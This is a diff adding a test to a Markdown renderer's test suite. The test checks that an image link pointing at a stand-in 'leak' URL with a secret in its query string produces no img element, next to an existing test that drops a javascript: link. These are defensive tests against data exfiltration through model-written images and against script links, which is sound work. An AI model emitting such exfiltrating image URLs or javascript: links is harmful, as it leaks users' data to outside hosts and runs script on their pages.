@@ -35,6 +35,14 @@ describe("Markdown", () => {
     expect(html).toMatch(/<a [^>]*href="https:\/\/example\.org\/issues"[^>]*>https:\/\/example\.org\/issues<\/a>\./);
   });
 
+  it("renders no image element, so nothing is fetched from an address the model wrote", () => {
+    const html = render("![x](https://example.invalid/leak?d=secret)");
+
+    expect(html).not.toContain("<img");
+    expect(html).not.toContain("example.invalid");
+    expect(html).toContain("[image: x]");
+  });
+
   it("drops javascript: links", () => {
     const html = render("[x](javascript:alert(1))");
 
